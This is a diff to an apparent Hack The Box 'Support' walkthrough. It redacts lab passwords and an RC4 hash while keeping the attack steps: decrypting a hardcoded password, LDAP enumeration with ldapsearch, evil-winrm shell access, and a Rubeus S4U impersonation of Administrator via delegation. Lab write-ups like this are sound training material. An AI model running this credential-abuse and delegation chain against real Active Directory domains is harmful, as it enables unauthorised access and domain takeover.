@@ -121,16 +121,16 @@ public static string getPassword()
     return Encoding.Default.GetString(array2);
 }
 
-private static string enc_password = "0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E";
+private static string enc_password = "<redacted>";
 private static byte[] key = Encoding.ASCII.GetBytes("armando");
 ```
 
-That wasn't strong encryption. Everything needed to reverse it was already inside the program. Here's a small Python version of the same routine:
+That wasn't strong encryption. Everything needed to reverse it was already inside the program so using a simple Python version of the same routine:
 
 ```python
 import base64
 
-encrypted = base64.b64decode("0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E")
+encrypted = base64.b64decode("<redacted>")
 key = b"armando"
 
 password = bytes(
@@ -141,8 +141,8 @@ password = bytes(
 print(password.decode())
 ```
 
-```text
-nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz
+```bash
+<redacted>
 ```
 
 I also noticed this password was used by another function to authenticate for LDAP queries. That gave me somewhere to try it.
@@ -152,27 +152,21 @@ I also noticed this password was used by another function to authenticate for LD
 The executable used the `ldap@support.htb` account, so I tried an authenticated search against the domain:
 
 ```bash
-ldapsearch -H ldap://support.htb \
-  -D 'ldap@support.htb' \
-  -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' \
-  -b 'DC=support,DC=htb' '(objectClass=*)'
+ldapsearch -H ldap://support.htb -D 'ldap@support.htb' -w '<redacted>' -b 'DC=support,DC=htb' '(objectClass=*)'
 ```
 
 It returned quite a lot of information, including a `CN=Users` container. I narrowed the search to that container:
 
 ```bash
-ldapsearch -H ldap://support.htb \
-  -D 'ldap@support.htb' \
-  -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' \
-  -b 'CN=Users,DC=support,DC=htb' '(objectClass=*)'
+ldapsearch -H ldap://support.htb -D 'ldap@support.htb' -w '<redacted>' -b 'CN=Users,DC=support,DC=htb' '(objectClass=*)'
 ```
 
-While going through the results, the `support` account caught my attention. Its `info` attribute contained a value that looked suspiciously like a password:
+While going through the results, the `support` account had password in `info`:
 
 ```ldif
 dn: CN=support,CN=Users,DC=support,DC=htb
 cn: support
-info: Ironside47pleasure40Watchful
+info: <redacted>
 memberOf: CN=Shared Support Accounts,CN=Users,DC=support,DC=htb
 memberOf: CN=Remote Management Users,CN=Builtin,DC=support,DC=htb
 ```
@@ -182,7 +176,7 @@ That was a pretty bad place to store a password. LDAP attributes like `info` can
 The group membership was useful too. `support` belonged to **Remote Management Users**, and WinRM was already open on port 5985. I tried the recovered credentials with Evil-WinRM and got a shell as `support`, along with the user flag.
 
 ```bash
-evil-winrm -i 10.129.30.59 -u support -p 'Ironside47pleasure40Watchful'
+evil-winrm -i 10.129.30.59 -u support -p '<redacted>'
 ```
 
 ## BloodHound: Finding a Path to the DC
@@ -229,7 +223,7 @@ From the Evil-WinRM session, I checked the machine account quota:
 Get-ADObject (Get-ADDomain).DistinguishedName -Property 'ms-DS-MachineAccountQuota'
 ```
 
-```text
+```powershell
 DistinguishedName         : DC=support,DC=htb
 ms-DS-MachineAccountQuota : 10
 ```
@@ -242,7 +236,7 @@ Before changing anything, I checked whether the target already had an RBCD confi
 Get-DomainComputer DC | Select-Object Name, msds-allowedtoactonbehalfofotheridentity
 ```
 
-```text
+```powershell
 name  msds-allowedtoactonbehalfofotheridentity
 ----  ----------------------------------------
 DC
@@ -334,13 +328,13 @@ First, I used Rubeus to calculate the Kerberos keys for the machine account pass
 The output included the following RC4 key:
 
 ```text
-rc4_hmac : 58A478135A93AC3BF058A5EA0E8FDB71
+rc4_hmac : 58A478xxxxxxxxxxxxxxxxxxxxxxxxxxx
 ```
 
 Then I requested a ticket for `Administrator` to the DC's CIFS service:
 
 ```powershell
-.\Rubeus.exe s4u /user:FAKE-COMP01$ /rc4:58A478135A93AC3BF058A5EA0E8FDB71 /impersonateuser:Administrator /msdsspn:cifs/dc.support.htb /domain:support.htb /ptt /nowrap
+.\Rubeus.exe s4u /user:FAKE-COMP01$ /rc4:58A478xxxxxxxxxxxxxxxxxxxxxxxxxxx /impersonateuser:Administrator /msdsspn:cifs/dc.support.htb /domain:support.htb /ptt /nowrap
 ```
 
 Rubeus showed both S4U steps succeeding:
